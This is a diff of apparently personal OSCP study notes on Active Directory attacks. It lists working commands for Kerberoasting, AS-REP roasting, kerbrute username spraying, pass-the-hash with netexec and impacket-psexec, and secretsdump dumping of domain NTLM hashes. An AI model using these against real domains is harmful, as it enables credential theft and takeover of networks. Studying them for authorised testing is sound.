@@ -157,17 +157,16 @@ or  when you don't have user info
 - impacket-GetUserSPNs -request -dc-ip <domain url or ip> <domain host name>   (as anonymouse user request)
  e.g. GetNPUsers.py htb.local/ -dc-ip forest.htb -request
 
-```
  
 ### If we got one or some username/password, we can try:
  make a userlist and password list
 - [On kali] netexec (instead of crackmapaexec), impacket-GetNPUsers/GetNPUsers.py, impacket-GetUserSPNs，targetedKerberoast.py, secrets-dump  to get more users' hash info. 
+   or Try kerbrute 
+---> https://github.com/WDavid404/OSCP/issues/5#issuecomment-2009579377
 - [On kali] upload file/ntlm_theft and responder 
 - [In a windows machine] mimikatz, Invoke-Kerberoast.ps1
 - [On kali] impacket-psexec: login to the host as admin
 
-#### Try kerbrute   
-kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
 
 #### Use username, password or hash info (Should try BOTH with and without --local-auth)
 `netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' --continue-on-success （不需要指定domain也可以，会用默认的domain）`
@@ -189,7 +188,7 @@ impacket-psexec -hashes 000000000000000000000000000000000:8d7a47a6f9f66b97b1bae4
 impacket-secretsdump -just-dc example.local/username:password@<dc-ip>
 # -just-dc-ntlm: Extract only NTDS.DIT data (NTLM hashes only).
 impacket-secretsdump -just-dc-ntlm example.local/username:password@<dc-ip>
-```
+
 
 ### Try using bloodhound  as the one of last methods
 https://github.com/WDavid404/OSCP/issues/5#issuecomment-2266691234
